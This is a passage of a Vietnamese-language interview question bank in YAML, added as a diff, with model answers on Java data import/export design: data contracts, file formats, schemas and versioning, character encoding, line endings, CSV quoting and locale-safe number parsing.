@@ -1,0 +1,1405 @@
+interviewQuestion:
+  - groupID: 1
+    groupName: Hợp đồng dữ liệu, định dạng, schema và encoding
+    questions:
+      - index: 0
+        question: "Bạn sẽ xác định hợp đồng dữ liệu, nguồn nhập và đích xuất trước khi thiết kế một luồng import/export trong ứng dụng Java như thế nào?"
+        knowledge: "Các thành phần của hợp đồng trao đổi dữ liệu (data contract): danh sách trường, kiểu dữ liệu, bắt buộc/tùy chọn, encoding, nguồn/đích lưu trữ, chế độ cập nhật (append/upsert/replace) và cơ chế phản hồi kết quả."
+        answer: |
+          **Trả lời trực diện:**
+          Trước khi viết bất kỳ dòng code parser nào, mình khóa chặt **Hợp đồng trao đổi dữ liệu (Data Contract)** gồm: cấu trúc schema & quy ước encoding, nguồn nhập/đích xuất (HTTP upload, S3, SFTP), **chế độ ghi (Append / Upsert / Replace)**, chiến lược xử lý lỗi (fail-fast hay bỏ qua từng dòng) và định dạng báo cáo phản hồi.
+
+          **Các thành phần bắt buộc cần chốt:**
+          - **Lược đồ & Ngữ nghĩa:** Danh sách cột/trường, kiểu dữ liệu, đơn vị đo, múi giờ, `required/optional`, khóa tự nhiên để đối chiếu trùng lặp, và mã hóa ký tự (`UTF-8`).
+          - **Nguồn nhập & Đích xuất:** Kích thước tối đa, giao thức truyền (multipart upload, S3 presigned URL, SFTP), và định dạng tệp phản hồi/báo cáo lỗi.
+          - **Chế độ cập nhật (Write Semantics):** `APPEND` (chỉ thêm mới), `UPSERT` (thêm hoặc cập nhật theo business key), hay `REPLACE` (thay thế toàn bộ phạm vi dữ liệu).
+          - **Cam kết vận hành:** Đồng bộ vs chạy nền bất đồng bộ, ngưỡng timeout và cơ chế chạy lại an toàn (idempotency).
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```yaml
+          contract:
+            format: CSV (UTF-8, delimiter=',', quote='"')
+            businessKey: sku
+            writeMode: UPSERT
+            errorPolicy: PARTIAL_SKIP_AND_REPORT # Lưu bản ghi hợp lệ, xuất CSV lỗi chi tiết
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy thiếu `writeMode`:** Nếu không chốt rõ `UPSERT` vs `APPEND` hay cách xử lý trường trống trong CSV khi cập nhật (bỏ qua không sửa vs xóa trắng giá trị cũ), hai bên rất dễ hiểu nhầm làm mất dữ liệu khi nhập lại tệp.
+          - Luôn chốt trước cả **định dạng báo cáo lỗi** trả về cho người dùng/đối tác ngay từ lúc thiết kế hợp đồng.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn lựa chọn CSV, JSON, XML, Excel hoặc định dạng chuyên dụng dựa trên đặc điểm dữ liệu và yêu cầu trao đổi ra sao?"
+        knowledge: "Đặc trưng kỹ thuật và đánh đổi từng định dạng: CSV (phẳng, nhẹ, streaming dễ nhưng thiếu kiểu và lồng nhau), JSON (phân cấp, phổ biến cho API/NDJSON nhưng lặp khóa), XML (schema/namespace chặt, nặng), Excel (đa sheet, thân thiện người dùng cuối nhưng nặng) và định dạng chuyên dụng (cố định độ rộng/nhị phân tối ưu băng thông)."
+        answer: |
+          **Trả lời trực diện:**
+          Việc chọn định dạng phụ thuộc vào **cấu trúc dữ liệu (phẳng hay phân cấp), đối tượng sử dụng (người dùng cuối hay hệ thống), yêu cầu validate schema và dung lượng truyền tải** — không có định dạng tốt nhất cho mọi bài toán.
+
+          **Bảng so sánh đánh đổi 5 định dạng phổ biến:**
+
+          | Định dạng | Phù hợp nhất khi | Điểm yếu / Đánh đổi |
+          |---|---|---|
+          | **CSV** | Dữ liệu phẳng dạng bảng, dung lượng rất lớn, cần streaming nhẹ. | Không hỗ trợ lồng nhau, không tự mang metadata kiểu dữ liệu/encoding. |
+          | **JSON / NDJSON** | Dữ liệu phân cấp, tích hợp API/microservice; NDJSON dễ stream từng dòng. | Lặp tên khóa gây tốn dung lượng; cần JSON Schema nếu muốn kiểm chặt. |
+          | **XML** | Tích hợp ngân hàng/thuế/y tế đòi hỏi Namespace + XSD chặt và chữ ký số XML. | Kích thước lớn (verbose), chậm khi parse DOM, có rủi ro bảo mật XXE. |
+          | **Excel (`.xlsx`)** | Người dùng nghiệp vụ nhập/xem trực tiếp, cần nhiều sheet, định dạng/kiểu ô. | Nặng RAM (dạng XML nén trong ZIP), cần `SXSSFWorkbook`/SAX streaming khi lớn. |
+          | **Định dạng chuyên dụng** (Fixed-width, EDI, Parquet/Avro) | Hệ thống legacy ngân hàng (fixed-width) hoặc dữ liệu phân tích lớn (Parquet/Avro). | Cần parser chuyên biệt, khó đọc trực tiếp bằng mắt thường khi debug. |
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```text
+          - Xuất 2 triệu dòng log giao dịch cho đối tác kỹ thuật -> NDJSON hoặc CSV nén gzip (streaming O(1) RAM)
+          - Xuất bảng tổng hợp 5.000 dòng cho kế toán chỉnh sửa -> Excel .xlsx (2 sheets: Dữ liệu + Tổng hợp)
+          - Hóa đơn điện tử B2G/Ngân hàng -> XML tuân thủ XSD + XML Signature
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy dùng Excel làm định dạng trao đổi hệ thống-với-hệ thống (M2M):** File `.xlsx` rất dễ phát sinh sai lệch do người dùng mở ra lưu lại làm tự biến đổi ngày tháng, mất số `0` đầu mã (`00123` -> `123`) — chỉ dùng Excel cho giao tiếp với con người.
+          - Khi JSON có hàng triệu bản ghi, nên ưu tiên **NDJSON (JSON Lines)** thay vì bọc toàn bộ trong một mảng `[...]` lớn.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ phân biệt trách nhiệm của tầng đọc định dạng, ánh xạ dữ liệu, kiểm tra hợp lệ và lưu trữ trong kiến trúc import như thế nào?"
+        knowledge: "Nguyên tắc tách biệt mối quan tâm (separation of concerns) trong pipeline nhập: parser đọc cú pháp thuần túy -> mapper ánh xạ sang mô hình trung gian -> validator kiểm tra ràng buộc nghiệp vụ/tồn tại -> persistence writer lưu trữ giao dịch."
+        answer: |
+          **Trả lời trực diện:**
+          Mình tách luồng import thành 4 tầng độc lập theo nguyên tắc **Separation of Concerns**: **Parser** (đọc cú pháp thô từ byte/stream), **Mapper** (chuyển sang DTO trung gian và ép kiểu), **Validator** (kiểm tra ràng buộc nghiệp vụ/DB) và **Persistence Writer** (ghi theo lô trong ranh giới transaction).
+
+          **Trách nhiệm rạch ròi của từng tầng:**
+          1. **Parser (Format Reader):** Chỉ quan tâm định dạng vật lý (tách dòng CSV, đọc token JSON, đọc sheet Excel), gắn kèm số dòng/vị trí vật lý, tuyệt đối không gọi DB hay chứa quy tắc nghiệp vụ.
+          2. **Mapper & Normalizer:** Chuẩn hóa chuỗi (`trim`, Unicode NFC), chuyển đổi kiểu cơ bản (`String -> BigDecimal/LocalDate`) thành Input DTO, bắt lỗi định dạng trường.
+          3. **Validator:** Kiểm tra quy tắc liên trường (`startDate <= endDate`) và kiểm tra stateful với DB (tồn tại khóa ngoại, trùng khóa) theo lô.
+          4. **Persistence Writer:** Thực thi `INSERT/UPSERT` theo từng chunk/batch trong transaction và tổng hợp kết quả.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          // Pipeline tách tầng rõ ràng -> dễ test từng tầng và tái dùng cho cả CSV lẫn Excel
+          RawRow raw = csvParser.nextRow();               // Tầng 1: Parser (cú pháp + lineNumber)
+          ImportOrderDto dto = mapper.toDto(raw);         // Tầng 2: Mapper (kiểu dữ liệu)
+          List<FieldError> errs = validator.check(dto);   // Tầng 3: Validator (nghiệp vụ + DB batch lookup)
+          if (errs.isEmpty()) writer.enqueue(dto);        // Tầng 4: Writer (batch transaction)
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Lợi ích lớn nhất:** Khi đối tác đổi định dạng từ CSV sang NDJSON hoặc Excel, bạn chỉ cần viết thêm một **Parser mới**, toàn bộ tầng Mapper, Validator và Persistence Writer giữ nguyên 100%!
+          - Không bao giờ để Parser chọc thẳng vào `Repository` hay `EntityManager` cho từng dòng — vừa vi phạm kiến trúc vừa gây `N+1` query.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ mô tả schema và quy tắc bắt buộc của một tệp trao đổi để các hệ thống sử dụng thống nhất ra sao?"
+        knowledge: "Phương pháp đặc tả hình thức cho tệp trao đổi: JSON Schema cho JSON, XSD cho XML, đặc tả header/cột và ràng buộc kiểu cho CSV/Excel cùng quy ước rõ ràng về giá trị mặc định, đơn vị và quy tắc mã hóa."
+        answer: |
+          **Trả lời trực diện:**
+          Để mọi hệ thống hiểu và kiểm chứng tệp trao đổi đồng nhất, không mô tả bằng tài liệu Word rời rạc mà phải dùng **đặc tả hình thức có thể kiểm chứng tự động (machine-readable schema)**: **JSON Schema** cho JSON, **XSD** cho XML, và **bảng đặc tả cột + validation spec** (như Frictionless Table Schema / OpenAPI) cho CSV/Excel.
+
+          **Các yếu tố bắt buộc trong một bản đặc tả tệp trao đổi:**
+          - **Định dạng & Bảng mã:** Encoding (`UTF-8` có/không BOM), ký tự xuống dòng (`LF`/`CRLF`), delimiter/quote với CSV, tên sheet chuẩn với Excel.
+          - **Danh sách trường & Ràng buộc:** Tên chính xác, kiểu dữ liệu, độ dài tối đa, regex mẫu, tập giá trị `enum`, `nullable` vs `required`, giá trị mặc định.
+          - **Ngữ nghĩa nghiệp vụ:** Đơn vị đo (`kg`, `VND`), chuẩn thời gian (`ISO 8601 UTC` hay `yyyy-MM-dd`), và quy ước giá trị rỗng.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```json
+          {
+            "$schema": "https://json-schema.org/draft/2020-12/schema",
+            "type": "object",
+            "required": ["sku", "priceVnd", "effectiveDate"],
+            "additionalProperties": false,
+            "properties": {
+              "sku": { "type": "string", "pattern": "^[A-Z0-9-]{4,32}$" },
+              "priceVnd": { "type": "integer", "minimum": 0 },
+              "effectiveDate": { "type": "string", "format": "date" }
+            }
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - Đưa schema (`*.schema.json`, `*.xsd`) vào kho mã nguồn dùng chung để **cả bên xuất và bên nhập** chạy kiểm thử tự động trên cùng một tệp chuẩn trong CI.
+          - Với CSV vốn không có khái niệm kiểu dữ liệu tích hợp sẵn, đặc tả schema phải nêu rõ cách phân biệt `"00123"` (chuỗi có số 0 đầu) và `""` (rỗng).
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ kiểm soát khác biệt giữa phiên bản schema mới và dữ liệu do đối tác dùng phiên bản cũ gửi tới như thế nào?"
+        knowledge: "Chiến lược quản lý phiên bản schema (schema versioning) và tương thích ngược (backward compatibility): trường phiên bản tường minh, chính sách trường tùy chọn có giá trị mặc định, tránh đổi nghĩa/xóa trường đang dùng và bộ adapter chuyển đổi theo phiên bản."
+        answer: |
+          **Trả lời trực diện:**
+          Để không làm gián đoạn đối tác cũ khi nâng cấp schema, mình gắn **số phiên bản schema tường minh** (qua tên tệp, header HTTP/cột hoặc thẻ gốc XML/JSON), giữ tương thích ngược bằng cách chỉ thêm trường mới **tùy chọn có giá trị mặc định**, và dùng **Versioned Adapter** ánh xạ mọi phiên bản cũ về mô hình lõi hiện tại.
+
+          **Chiến lược tiến hóa schema an toàn:**
+          - **Nhận diện phiên bản:** Đọc `schemaVersion` (hoặc namespace XSD `.../v1`, `.../v2`; hoặc kiểm tra bộ cột header CSV) ngay đầu pipeline trước khi parse chi tiết.
+          - **Quy tắc tương thích ngược (Minor changes):** Chỉ thêm cột/trường mới ở trạng thái optional với fallback an toàn; tuyệt đối không đổi tên cột đang dùng, không đổi đơn vị hoặc thu hẹp miền giá trị trên cùng version.
+          - **Chuyển tiếp khi Breaking Change (Major v1 -> v2):** Hỗ trợ song song cả `V1ParserAdapter` và `V2ParserAdapter` đưa về cùng một `CanonicalImportDto`, đặt mốc thời gian ngưng hỗ trợ (Sunset/Deprecation) và thông báo cho đối tác còn gửi `v1`.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          ImportAdapter adapter = switch (detectSchemaVersion(headerOrMetadata)) {
+              case "1.0" -> new PartnerOrderV1Adapter(); // Tự gán giá trị mặc định cho trường mới của v2
+              case "2.0" -> new PartnerOrderV2Adapter();
+              default -> throw new UnsupportedSchemaVersionException("Phiên bản không hỗ trợ");
+          };
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy trong CSV khi thêm cột mới:** Nếu parser đọc cột theo chỉ số cố định (`row[3]`) thay vì theo tên cột (`row.get("taxRate")`), việc chèn thêm một cột mới ở giữa file sẽ làm lệch toàn bộ cột phía sau của đối tác cũ!
+          - Nên lưu lại `schemaVersion` đã dùng vào metadata của `import_job` để phục vụ truy vết và kiểm toán khi đối chiếu lại file cũ sau nhiều tháng.
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Bạn sẽ phát hiện và xử lý trường hợp encoding không khớp, xuất hiện BOM hoặc ký tự Unicode bị hỏng ra sao?"
+        knowledge: "Cơ chế mã hóa ký tự (UTF-8, ISO-8859-1, Windows-1252), ký tự Byte Order Mark (`U+FEFF` ở đầu tệp làm lệch tên cột đầu), lỗi mojibake khi giải mã sai charset và cấu hình `CharsetDecoder` với chế độ báo lỗi nghiêm ngặt thay vì âm thầm thay thế ký tự."
+        answer: |
+          **Trả lời trực diện:**
+          Để ngăn lỗi hỏng chữ (mojibake) và lệch tên cột đầu tiên do BOM (`U+FEFF`), mình **chỉ định tường minh `UTF-8`** khi đọc ghi, cấu hình `CharsetDecoder` ở chế độ **`CodingErrorAction.REPORT`** để fail-fast khi gặp byte không hợp lệ thay vì âm thầm đổi thành ký tự `?`/``, và chủ động bóc tách BOM ở đầu luồng.
+
+          **Cơ chế & cách xử lý các tình huống encoding phổ biến:**
+          - **Xử lý BOM (`0xEF 0xBB 0xBF` ở UTF-8, hoặc `U+FEFF` sau khi giải mã):** Excel trên Windows thường xuất CSV UTF-8 có gắn BOM. Nếu không loại bỏ, tên cột đầu tiên đọc vào sẽ là `"\uFEFForderId"` thay vì `"orderId"`, khiến kiểm tra header báo "Thiếu cột `orderId`" dù nhìn bằng mắt thường hoàn toàn giống nhau! Dùng `BOMInputStream` (Apache Commons IO) hoặc cắt `'\uFEFF'` ở ký tự đầu của dòng header.
+          - **Ngăn mất dữ liệu âm thầm:** Khi dùng `new InputStreamReader(in, StandardCharsets.UTF_8)`, Java mặc định dùng `CodingErrorAction.REPLACE` — biến chuỗi hỏng Windows-1252/CP1258 thành ký tự lạ `` (`U+FFFD`) mà không báo lỗi! Hãy truyền `StandardCharsets.UTF_8.newDecoder().onMalformedInput(CodingErrorAction.REPORT)` để phát hiện ngay tệp sai bảng mã.
+          - **Khi xuất CSV cho người dùng Windows Excel:** Có thể chủ động ghi UTF-8 BOM ở đầu file xuất để Excel mở trực tiếp không bị lỗi font tiếng Việt.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          CharsetDecoder strictUtf8 = StandardCharsets.UTF_8.newDecoder()
+              .onMalformedInput(CodingErrorAction.REPORT)
+              .onUnmappableCharacter(CodingErrorAction.REPORT);
+          try (BufferedReader reader = new BufferedReader(new InputStreamReader(bomInputStream, strictUtf8))) {
+              // Ném MalformedInputException ngay nếu file thực chất là Windows-1252/Latin1 chứ không phải UTF-8
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy lớn nhất:** Không bao giờ dùng `new FileReader(file)` hay `String.getBytes()` không truyền `Charset` (trước JDK 18 nó lấy encoding mặc định của OS — chạy đúng trên macOS/Linux UTF-8 nhưng hỏng trên Windows CP1252!).
+          - Thư viện phát hiện encoding tự động (như `juniversalchardet`) chỉ mang tính phỏng đoán xác suất với tệp ngắn -> nên quy định cứng `UTF-8` trong hợp đồng, chỉ fallback có cảnh báo khi đối tác legacy bắt buộc.
+        readmeRelated:
+          anchorList: []
+      - index: 6
+        question: "Bạn sẽ lựa chọn cách xử lý các kiểu xuống dòng khác nhau khi đọc tệp từ nhiều hệ điều hành như thế nào?"
+        knowledge: "Sự khác biệt giữa quy ước xuống dòng `LF` (`\\n` Unix/macOS), `CRLF` (`\\r\\n` Windows) và `CR` (`\\r`), vai trò của bộ đọc hỗ trợ nhận diện linh hoạt và tách bạch ký tự xuống dòng kết thúc bản ghi với xuống dòng nằm trong chuỗi được bọc dấu nháy."
+        answer: |
+          **Trả lời trực diện:**
+          Tệp đến từ Linux/macOS (`LF` `\n`), Windows (`CRLF` `\r\n`) hay Excel Mac cũ (`CR` `\r`) không được xử lý bằng `String.split("\n")` thủ công (vì sẽ sót `\r` ở cuối giá trị cột cuối cùng và cắt nhầm chuỗi có xuống dòng bên trong dấu nháy); thay vào đó phải dùng **stateful parser hỗ trợ chuẩn đa kiểu xuống dòng** (`BufferedReader.readLine()` cho NDJSON hoặc thư viện CSV chuyên dụng như Apache Commons CSV/OpenCSV).
+
+          **Cơ chế & rủi ro khi tự tách dòng:**
+          - **Dư ký tự `\r` ẩn:** Nếu dùng `split("\n")` trên file Windows `CRLF`, cột cuối cùng của bản ghi sẽ mang theo `\r` (ví dụ `"ACTIVE\r"`), làm phép so sánh `"ACTIVE".equals(status)` trả về `false` đầy khó hiểu!
+          - **Xuống dòng nằm trong một ô CSV:** Một ô địa chỉ hoặc ghi chú được bọc dấu nháy `"Số 10\nQuận 1"` có chứa `\n` bên trong. `BufferedReader.readLine()` bình thường sẽ **cắt đôi** bản ghi này thành 2 dòng hỏng cấu trúc; chỉ CSV parser có máy trạng thái theo dõi trạng thái đang mở ngoặc kép (`inQuotes`) mới biết đó là nội dung ô chứ chưa kết thúc bản ghi.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          // ĐÚNG: Dùng Apache Commons CSV tự động xử lý cả LF, CRLF và xuống dòng nằm trong dấu nháy kép
+          CSVFormat format = CSVFormat.RFC4180.builder()
+              .setHeader().setSkipHeaderRecord(true).build();
+          try (CSVParser parser = format.parse(reader)) {
+              for (CSVRecord record : parser) { /* ... */ }
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - Khi **xuất tệp CSV** theo chuẩn RFC 4180 hoặc gửi cho người dùng Windows, nên cấu hình `recordSeparator` tường minh (`"\r\n"` hoặc `"\n"` theo hợp đồng) thay vì `System.lineSeparator()` khiến kết quả file xuất thay đổi tùy OS của container chạy ứng dụng!
+          - Lưu ý phân biệt **số dòng vật lý** (physical line trong trình soạn thảo, tính cả xuống dòng trong ô) và **số thứ tự bản ghi** (`recordNumber`) khi báo lỗi cho người dùng.
+        readmeRelated:
+          anchorList: []
+  - groupID: 2
+    groupName: Xử lý CSV và chuyển đổi kiểu dữ liệu
+    questions:
+      - index: 0
+        question: "Bạn sẽ phân tích cách dấu phân cách, dấu nháy và ký tự xuống dòng bên trong ô ảnh hưởng đến việc đọc CSV ra sao?"
+        knowledge: "Quy chuẩn RFC 4180 cho CSV: phân biệt dấu phân tách trường (delimiter `,` hoặc `;`), quy tắc bọc dấu nháy kép cho ô chứa delimiter hoặc ký tự xuống dòng nội tại, và quy tắc escape dấu nháy kép bên trong ô bằng cách nhân đôi (`''` hoặc hai dấu nháy kép)."
+        answer: |
+          **Trả lời trực diện:**
+          Đọc CSV không thể dùng `line.split(",")` vì theo **RFC 4180**, một ô hợp lệ có thể chứa chính dấu phân tách `,`, ký tự xuống dòng `\n`, hoặc dấu nháy kép `"` được escape bằng cách nhân đôi `""` — mọi parser chuẩn đều phải dùng máy trạng thái (state machine) theo dõi đóng/mở dấu nháy.
+
+          **Cơ chế xử lý 3 ký tự đặc biệt theo RFC 4180:**
+          - **Dấu phân cách (Delimiter):** Thường là `,`, nhưng ở một số locale châu Âu Excel xuất CSV dùng `;` (vì `,` dùng cho dấu thập phân). Ô chứa dấu phân cách bắt buộc phải bọc trong `"..."` (ví dụ `"Quận 1, TP.HCM"`).
+          - **Dấu nháy kép bên trong ô:** Phải thoát bằng cách nhân đôi thành `""` (ví dụ chuỗi `Màn hình 27"` viết thành `"Màn hình 27"""`).
+          - **Xuống dòng bên trong ô:** Chỉ được coi là nội dung ô khi đang ở bên trong cặp ngoặc kép; nếu chưa đóng ngoặc kép, ký tự `\n` không kết thúc bản ghi.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```text
+          Dòng CSV hợp lệ theo RFC 4180:
+          SKU-1,"Laptop 15"", bản Pro","Giao giờ hành chính
+          Gọi trước 15 phút",15000000
+          -> Gồm 4 ô: [SKU-1] | [Laptop 15", bản Pro] | [Giao giờ hành chính\nGọi trước 15 phút] | [15000000]
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy `line.split(",")`:** Gặp `"1,000,000"` hoặc `"Số 5, Đường A"` sẽ cắt sai số cột tức thì; ngoài ra trong Java, `"a,b,,".split(",")` mặc định loại bỏ các chuỗi rỗng ở cuối dòng trừ khi truyền `limit = -1`!
+          - Khi cấu hình parser (Commons CSV / Univocity), luôn khóa tường minh `delimiter` và `quote` theo hợp đồng thay vì tự đoán mò qua dòng đầu dễ sai nếu dòng đầu có dấu `;` trong văn bản.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ xử lý một dòng CSV có số cột không đúng hoặc dấu nháy chưa đóng mà vẫn ghi nhận lỗi chính xác như thế nào?"
+        knowledge: "Cơ chế máy trạng thái của bộ phân tích CSV (stateful parser): giới hạn độ dài tối đa của một ô/bản ghi để tránh đọc tràn tệp khi dấu nháy không đóng, kiểm tra độ khớp số cột so với header và ghi nhận số dòng logic lẫn số dòng vật lý khi báo lỗi."
+        answer: |
+          **Trả lời trực diện:**
+          Khi đọc CSV có lỗi cú pháp, mình phải kiểm tra `record.isConsistent()` (khớp số cột với header) ở từng bản ghi, đặt **giới hạn độ dài tối đa cho một ô/bản ghi** để chặn dấu nháy chưa đóng nuốt trọn phần còn lại của tệp đến EOF, và ghi nhận cả số thứ tự bản ghi lẫn số dòng vật lý để báo lỗi chính xác.
+
+          **Cơ chế phát hiện & khoanh vùng hai lỗi kinh điển:**
+          - **Số cột không khớp (`record.size() != headerCount`):** Thường do thiếu dấu nháy bọc ô có dấu `,` (thừa cột) hoặc mất ô cuối (thiếu cột). Nếu lỗi ở một dòng hợp lệ về cú pháp nháy, ghi nhận lỗi cú pháp cho dòng đó (`INVALID_COLUMN_COUNT`) và tiếp tục sang dòng kế theo chính sách.
+          - **Dấu nháy chưa đóng (`"abc...` quên `"` ở cuối):** Stateful parser sẽ tiếp tục nuốt mọi dòng phía sau vào trong cùng một ô cho tới EOF rồi nổ lỗi ở dòng cuối cùng, hoặc gây tràn RAM nếu tệp hàng trăm MB! Đặt `maxCharsPerColumn` (ví dụ `64KB`, Univocity có sẵn `setMaxCharsPerColumn`) sẽ ngắt lỗi ngay tại gần vị trí phát sinh và báo file hỏng cấu trúc (fail-fast vì không xác định được ranh giới bản ghi sau đó).
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          if (!record.isConsistent()) {
+              errors.add(RowError.syntax(
+                  record.getRecordNumber(), parser.getCurrentLineNumber(),
+                  "Kỳ vọng " + expectedCols + " cột nhưng nhận " + record.size()));
+              continue;
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với `ignoreSurroundingSpaces` / missing last empty column:** Nếu dòng cuối thiếu dấu phẩy hoặc có cột trống ở cuối, nhiều thư viện cần cấu hình rõ có cho phép dòng rỗng (`ignoreEmptyLines`) hay không để tránh báo sai ở dòng trắng cuối file (`\n` ở EOF).
+          - Khi gặp **dấu nháy chưa đóng** khiến ranh giới các dòng sau bị lệch hoàn toàn, nên chuyển sang **dừng toàn bộ file** (`FATAL_SYNTAX_ERROR`) thay vì cố đọc tiếp và tạo hàng nghìn lỗi giả.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ thiết kế cơ chế nhận diện và ánh xạ tên cột CSV khi thứ tự cột thay đổi ra sao?"
+        knowledge: "Kỹ thuật đọc dòng tiêu đề (header-based mapping): chuẩn hóa tên cột (loại bỏ BOM, khoảng trắng dư, thống nhất hoa/thường), lập bảng ánh xạ từ tên cột sang chỉ số vị trí động, đồng thời kiểm tra thiếu cột bắt buộc hay trùng tên cột."
+        answer: |
+          **Trả lời trực diện:**
+          Thay vì đọc cột theo vị trí cứng `record.get(0)`, mình luôn dùng **ánh xạ theo tên cột từ dòng Header (Header-Based Mapping)**: chuẩn hóa tên header (bóc BOM, `trim()`, chuẩn hóa hoa/thường), kiểm tra tập cột bắt buộc & trùng lặp ngay sau dòng 1, rồi lập bảng `Map<String, Integer>` ánh xạ tên cột sang vị trí động.
+
+          **Quy trình xác thực & ánh xạ header:**
+          1. **Chuẩn hóa tên cột:** Bóc ký tự BOM `\uFEFF` ở cột đầu tiên, `trim()` khoảng trắng thừa hai đầu, và quy đổi `toLowerCase(Locale.ROOT)` (hoặc bỏ dấu gạch dưới/khoảng trắng theo quy tắc chuẩn).
+          2. **Kiểm tra cấu trúc header trước khi đọc dữ liệu:**
+             - Phát hiện **trùng tên cột** (VD hai cột đều tên `email` -> fail-fast ngay vì ánh xạ sẽ mơ hồ!).
+             - Kiểm tra **thiếu cột bắt buộc** (`requiredHeaders.removeAll(actualHeaders)`) -> trả báo cáo thiếu cột ngay ở dòng 1 mà không cần đọc tiếp 500,000 dòng sau.
+             - Kiểm tra cột lạ theo chính sách (bỏ qua nếu tolerant hoặc từ chối nếu strict).
+          3. **Ánh xạ chỉ số động:** Tra cứu `Integer colIdx = headerIndexMap.get("sku")` một lần trước vòng lặp để truy cập từng dòng nhanh `O(1)`.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          Map<String, Integer> colIndex = normalizeAndValidateHeaders(parser.getHeaderNames(), Set.of("sku", "price"));
+          int skuIdx = colIndex.get("sku");
+          int priceIdx = colIndex.get("price");
+          for (CSVRecord rec : parser) {
+              String sku = rec.get(skuIdx);
+              String price = rec.get(priceIdx);
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy của một số thư viện CSV mặc định:** Apache Commons CSV mặc định sẽ **âm thầm ghi đè** hoặc bỏ qua nếu không bật `DuplicateHeaderMode.DISALLOW` -> bắt buộc kiểm tra trùng tên cột tường minh.
+          - Nếu file quá lớn chỉ có 1 dòng header bị sai tên cột, việc validate header ngay đầu luồng giúp tiết kiệm toàn bộ thời gian parse và tra DB phía sau.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ chuyển đổi giá trị số theo locale mà không làm sai dấu thập phân hoặc dấu phân tách hàng nghìn như thế nào?"
+        knowledge: "Ảnh hưởng của `Locale` đến ký tự phân tách thập phân (`.` vs `,`) và nhóm hàng nghìn; cách dùng `DecimalFormat`/`NumberFormat` cấu hình chặt theo hợp đồng cố định hoặc ép từ chối chuỗi mơ hồ trước khi chuyển sang `BigDecimal` để tránh mất độ chính xác."
+        answer: |
+          **Trả lời trực diện:**
+          Không bao giờ dùng `Double.parseDouble()` cho số thập phân tài chính hay dựa vào `Locale.getDefault()` của máy chủ; mình quy định một **chuẩn định dạng số cố định trong hợp đồng** (ưu tiên định dạng máy đọc chuẩn không có dấu phân cách hàng nghìn như `1234567.89`), hoặc dùng `DecimalFormat` gắn `Locale` tường minh + `setParseBigDecimal(true)` + kiểm tra **`ParsePosition` đã đọc hết toàn bộ chuỗi**.
+
+          **Cơ chế & các bẫy nguy hiểm khi parse số theo Locale:**
+          - **Mơ hồ giữa `.` và `,`:** Chuỗi `"1.234"` ở `Locale.US` là `1.234` (một phẩy hai ba tư), nhưng ở `Locale.GERMANY` hoặc `vi-VN` là `1234` (một nghìn hai trăm ba mươi tư) — lệch tới **1,000 lần**!
+          - **Bẫy `DecimalFormat.parse()` mặc định:** `NumberFormat.getInstance(Locale.US).parse("12abc")` chỉ đọc tới `"12"` và **không ném lỗi**, làm mất phần đuôi hoặc parse sai chuỗi `"12,34"` ở `Locale.GERMANY` nếu không kiểm tra `ParsePosition.getIndex() == input.length()`!
+          - **Bảo toàn độ chính xác:** Luôn bật `df.setParseBigDecimal(true)` để trả về `BigDecimal` trực tiếp, tránh đi qua `double`.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          DecimalFormatSymbols symbols = DecimalFormatSymbols.getInstance(Locale.GERMANY); // Dấu ',' thập phân
+          DecimalFormat df = new DecimalFormat("#,##0.##", symbols);
+          df.setParseBigDecimal(true);
+          ParsePosition pos = new ParsePosition(0);
+          BigDecimal val = (BigDecimal) df.parse(raw, pos);
+          if (val == null || pos.getIndex() != raw.length()) {
+              throw new IllegalArgumentException("Số không khớp định dạng hợp đồng: " + raw);
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Khuyến nghị thiết kế hợp đồng:** Với hệ thống trao đổi dữ liệu M2M (CSV/JSON), tốt nhất là **cấm dấu phân tách hàng nghìn** và chuẩn hóa dấu `.` thập phân (`^[+-]?\d+(\.\d+)?$`) để `new BigDecimal(raw)` chạy chính xác, nhanh và phi-locale.
+          - Lưu ý trong `Locale.FRENCH`, ký tự phân tách hàng nghìn là **non-breaking space (`\u00A0` hoặc `\u202F`)**, không phải dấu cách ASCII `0x20`!
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ xác định hợp đồng cho dữ liệu ngày giờ, múi giờ và độ chính xác khi nhập xuất qua nhiều hệ thống ra sao?"
